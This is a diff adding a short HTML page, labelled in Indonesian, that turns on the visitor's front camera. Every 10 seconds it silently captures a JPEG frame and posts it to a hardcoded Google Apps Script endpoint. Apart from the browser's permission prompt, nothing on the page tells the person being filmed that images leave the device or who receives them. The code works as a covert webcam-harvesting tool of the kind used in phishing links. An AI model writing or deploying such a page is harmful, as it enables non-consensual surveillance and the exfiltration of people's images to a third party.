@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Capture Kamera Depan</title>
+</head>
+<body>
+  <h2>Otomatis Ambil Gambar</h2>
+  <video id="video" width="320" height="240" autoplay playsinline></video>
+  <canvas id="canvas" width="320" height="240" style="display:none;"></canvas>
+  <script>
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const ctx = canvas.getContext('2d');
+
+    // Aktifkan kamera depan
+    navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+      .then(stream => video.srcObject = stream)
+      .catch(err => alert("Kamera error: " + err));
+
+    // Fungsi ambil gambar + upload
+    function autoCapture() {
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      const imageData = canvas.toDataURL('image/jpeg');
+
+      fetch('https://script.google.com/macros/s/AKfycbwo1dVwXPUtJpTn06t6yat0uLDUnbSno3q_GabEuddDk0cvXVHST0Zy_LIRDvDRipMJ/exec', {
+        method: 'POST',
+        body: JSON.stringify({ image: imageData }),
+        headers: { 'Content-Type': 'application/json' }
+      })
+      .then(res => console.log("Uploaded"))
+      .catch(err => console.error("Upload error:", err));
+    }
+
+    // Ambil gambar tiap 10 detik
+    setInterval(autoCapture, 10000);
+  </script>
+</body>
+</html>
